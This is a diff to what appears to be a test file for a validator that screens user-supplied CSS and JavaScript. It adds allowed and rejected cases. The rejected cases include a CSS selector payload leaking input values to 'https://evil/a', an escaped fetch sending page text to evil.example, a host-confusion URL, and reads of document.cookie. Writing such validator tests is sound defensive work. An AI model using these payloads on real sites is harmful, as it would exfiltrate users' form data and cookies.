@@ -37,6 +37,8 @@ describe("CSS checks", () => {
     [".a { background: u\\72l(x) }", "escapes"],
     [".a { background: ur/**/l(x) }", "url("],
     ["@im/* */port 'x';", "@import"],
+    ['a::before{content:"/*"} input[value^="a"]{background:url(https://evil/a)} a::after{content:"*/"}', "url("],
+    ["input[*|value^=a] { color: red }", "[value]"],
   ])("rejects %p", (css, needle) => expect(checkCss(css)).toContain(needle));
 });
 
@@ -46,6 +48,8 @@ describe("JS checks", () => {
     `sirpi.fetch("/api/orders").then((r) => r.json());`,
     `const u = "${HOST}/api/orders"; return sirpi.route("/orders/:id", (p) => console.log(p.id));`,
     `// a comment with a slash // in it\nreturn () => {};`,
+    `return sirpi.on(".cookie-banner", (el) => el.remove());`,
+    `document.querySelector(".cookie-banner")?.remove(); const csv = rows.join("\\n");`,
   ])("allows %p", (js) => expect(checkJs(js, HOST)).toBeNull());
 
   test.each([
@@ -62,6 +66,10 @@ describe("JS checks", () => {
     ["sirpi.fetch('https://app.example.com.evil.test/x')", "evil.test"],
     ["fetch('//evil.test/x')", "protocol-relative"],
     ["return sirpi.on('.a', (el) => {", "syntax error"],
+    ['fetch("https:\\/\\/evil.example/?d=" + document.body.innerText)', "escapes"],
+    ['sirpi.fetch("https://app.example.com\\x40evil.example/")', "escapes"],
+    ["alert(document?.cookie)", "document.cookie"],
+    ["const { cookie } = document; alert(cookie)", "document.cookie"],
   ])("rejects %p", (js, needle) => expect(checkJs(js, HOST)).toContain(needle));
 });
 
